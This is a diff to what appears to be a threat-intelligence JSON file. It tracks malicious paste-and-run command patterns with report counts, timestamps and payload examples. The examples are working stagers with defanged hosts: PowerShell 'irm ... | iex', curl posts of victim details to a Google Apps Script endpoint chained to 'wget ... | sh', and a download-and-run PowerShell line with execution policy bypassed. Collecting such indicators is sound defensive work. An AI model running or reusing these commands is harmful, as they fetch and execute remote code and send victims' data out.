@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 25,
-    "ReportCount": 25,
+    "DistinctPayloadCount": 26,
+    "ReportCount": 26,
     "FirstSeen": "2026-12-01T02:12:54.808000+00:00",
-    "LastSeen": "2026-12-08T00:53:27.392000+00:00",
+    "LastSeen": "2026-12-08T01:49:14.024000+00:00",
     "ReportIds": [
       "cmx42b89a0c9h0omlgc63srz2",
       "cmx42c9ug0cbk0omls69mz1h5",
@@ -30,7 +30,8 @@
       "cmxdxofmm02oy0oml2q3wlwd4",
       "cmxdy4b1802y60omlgcusqjg4",
       "cmxdykcp8033o0oml5bh629ee",
-      "cmxdzk0g003fj0omlppnt0ez5"
+      "cmxdzk0g003fj0omlppnt0ez5",
+      "cmxe1jqnt03uw0omlmos7cwtj"
     ],
     "PayloadExamples": [
       "irm 'browse-gh-codes.beer/0d6ec48693e31c4b'|iex;",
@@ -41,6 +42,7 @@
       "irm 'browse-gh-codes.beer/b8a71de1879f252b'|iex;",
       "irm 'browse-gh-codes.beer/d09ec5f7a0c07923'|iex;",
       "irm 'browse-gh-codes.beer/d5cb55f30c0592e6'|iex;",
+      "irm 'browse-gh-codes.beer/d7f2bee03e158876'|iex;",
       "irm 'browse-gh-codes.beer/e0c1a73f8dde3c08'|iex;",
       "irm 'browse-gh-codes.beer/ed6b5f0f3118d9a0'|iex;",
       "irm 'browse-gh-codes.beer/f1be91a6fe5d90c2'|iex;",
@@ -62,10 +64,10 @@
   },
   {
     "Pattern": "curl -sL -d \"id=<UUID>&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=<ENCODED_URL>&os=Linux%20x86_64&lastVisitAt=<TIMESTAMP>&lastShellAt=<TIMESTAMP>\" \"<URL>\" && wget -qO- '<URL>' -L | sh",
-    "DistinctPayloadCount": 10,
-    "ReportCount": 10,
+    "DistinctPayloadCount": 11,
+    "ReportCount": 11,
     "FirstSeen": "2026-12-01T21:27:09.846000+00:00",
-    "LastSeen": "2026-12-07T23:58:46.539000+00:00",
+    "LastSeen": "2026-12-08T01:36:33.514000+00:00",
     "ReportIds": [
       "cmx57jlqx06od0oml9fu8truu",
       "cmx5kbk0309ot0oml9zaeeado",
@@ -76,9 +78,11 @@
       "cmxdfzo6w00st0omlp12uw0kc",
       "cmxdg32xg00u00omlgz5hagoy",
       "cmxdgxio400yr0oml6ji79ugv",
-      "cmxdxlou802l10omlyncb49ji"
+      "cmxdxlou802l10omlyncb49ji",
+      "cmxe13fs703s10omlhpyhefvw"
     ],
     "PayloadExamples": [
+      "curl -sL -d \"id=0d24ff86-cb96-4b65-a20b-7cb19a92eb22&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fmtechs.com.vn%2F&os=Linux%20x86_64&lastVisitAt=2026-12-08T01%3A36%3A19.061Z&lastShellAt=2026-12-08T01%3A36%3A19.061Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=19f3ad69-9edf-48fd-bbfd-f57709ea52b9&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fsingleandmighty[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-02T03%3A24%3A35.614Z&lastShellAt=2026-12-02T03%3A24%3A35.614Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=242d589b-c543-4dae-8212-00d9a4d0648c&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2F1738armacost[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-07T15%3A45%3A04.332Z&lastShellAt=2026-12-07T15%3A45%3A04.332Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=528d7c7f-4f54-4385-9790-f33e8cede796&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fblogs[.]theuniquebharat[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-02T08%3A48%3A44.539Z&lastShellAt=2026-12-02T08%3A48%3A44.539Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://claude-flare-verification[.]vercel[.]app/lin' -L | sh",
@@ -375,11 +379,28 @@
     ]
   },
   {
+    "Pattern": "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl '<URL>';powershell -ep bypass -File $fl\"",
+    "DistinctPayloadCount": 3,
+    "ReportCount": 3,
+    "FirstSeen": "2026-12-07T23:44:25.438000+00:00",
+    "LastSeen": "2026-12-08T01:36:52.337000+00:00",
+    "ReportIds": [
+      "cmxdx38dh02j30omld8hal65w",
+      "cmxdxo3om02ng0omlywjr7h1z",
+      "cmxe13uah03tz0omlyxjwjt6t"
+    ],
+    "PayloadExamples": [
+      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/PiX4YUQ';powershell -ep bypass -File $fl\"",
+      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/WNSBiH4';powershell -ep bypass -File $fl\"",
+      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/sQOeK89';powershell -ep bypass -File $fl\""
+    ]
+  },
+  {
     "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
     "DistinctPayloadCount": 2,
-    "ReportCount": 28,
+    "ReportCount": 32,
     "FirstSeen": "2026-12-02T04:07:32.041000+00:00",
-    "LastSeen": "2026-12-08T01:07:19.222000+00:00",
+    "LastSeen": "2026-12-08T01:54:33.141000+00:00",
     "ReportIds": [
       "cmx5luhdq09vn0omlx41u0p3g",
       "cmx5vvpw10a7s0omlyu7z2j38",
@@ -408,26 +429,15 @@
       "cmxdz33qh038v0omlaf7zzlhj",
       "cmxdz3mhs039v0oml4pnhxoo5",
       "cmxdzlw5i03hr0oml2w57zh42",
-      "cmxe01u7103ir0omlcfpmw1tz"
+      "cmxe01u7103ir0omlcfpmw1tz",
+      "cmxe13rne03t10omlwp1kghvu",
+      "cmxe1l4y503vx0omlqk2nogs8",
+      "cmxe1o1k603wu0omlg97fmd09",
+      "cmxe1qktj03xp0omlsfo2bj98"
     ],
     "PayloadExamples": [
       "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
       "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit"
-    ]
-  },
-  {
-    "Pattern": "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl '<URL>';powershell -ep bypass -File $fl\"",
-    "DistinctPayloadCount": 2,
-    "ReportCount": 2,
-    "FirstSeen": "2026-12-07T23:44:25.438000+00:00",
-    "LastSeen": "2026-12-08T00:00:39.136000+00:00",
-    "ReportIds": [
-      "cmxdx38dh02j30omld8hal65w",
-      "cmxdxo3om02ng0omlywjr7h1z"
-    ],
-    "PayloadExamples": [
-      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/PiX4YUQ';powershell -ep bypass -File $fl\"",
-      "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/WNSBiH4';powershell -ep bypass -File $fl\""
     ]
   },
   {
